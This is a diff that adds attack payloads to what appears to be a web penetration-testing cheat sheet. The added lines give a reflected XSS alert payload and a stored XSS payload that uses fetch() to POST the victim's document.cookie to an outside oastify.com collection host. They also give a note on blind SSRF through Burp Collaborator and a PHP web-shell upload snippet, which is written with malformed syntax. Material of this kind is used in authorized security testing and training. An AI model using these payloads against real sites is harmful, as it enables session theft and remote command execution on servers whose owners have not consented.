@@ -84,6 +84,20 @@ sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users -C username,pas
 | ---- | -------------------------- |
 | 31   | SQL Injection              |
 | 32   | Cross-Site Scripting (XSS) |
+- Reflected XSS (Use stored XSS payload in URL and share with victim)
+```
+"><script>alert('You are hacked!')</script>
+```
+- Stored XSS (Cookie stealing)
+```
+"><script>
+fetch('http://fk36qcfh4sd081zfl8cgih04kvqmec21.oastify.com', {
+method: 'POST',
+mode: 'no-cors',
+body:document.cookie
+});
+</script>
+```
 ### **Phase 7: Authorization & Business Logic Testing**
 | S.no | Vulnerability        |
 | ---- | -------------------- |
@@ -110,7 +124,12 @@ sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users -C username,pas
 | ---- | ------------------------- |
 | 36   | SSRF Attack               |
 | 37   | File Upload Vulnerability |
+- Blind SSRF
+	Use burp suite collaborator, copy URL from their and paste it into the website input field
 - File upload (PHP)
 ```
+filename: image.php
+Content-Type: application/x-php
+
 <?php execute($_GET('cmd')); ?>
 ```
